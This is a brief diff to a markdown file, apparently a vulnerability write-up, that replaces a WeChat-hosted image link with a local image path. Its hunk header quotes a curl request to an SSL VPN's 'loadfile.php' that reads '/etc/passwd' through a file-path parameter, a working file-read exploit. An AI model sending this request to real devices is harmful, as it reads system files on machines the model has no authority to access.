@@ -13,7 +13,7 @@ curl --insecure  https://<host>:85/svpn_html/loadfile.php?file=/etc/./passwd -H 
 
 ```
 
-![](https://mmbiz.qpic.cn/sz_mmbiz_png/W3ujp2P7OjARkXD5FOjonOrfcK6Xr6QOVaCrI21fu9F1DcBPekwcPFBf8Q8vCrI4Qmiaia2YaMExoogwic2TSnNKQ/640?wx_fmt=png&wxfrom=5&wx_lazy=1&wx_co=1)
+![](images/NKIVK640?wx_fmt=png&wxfrom=5&wx_lazy=1&wx_co=1)
 
 
 
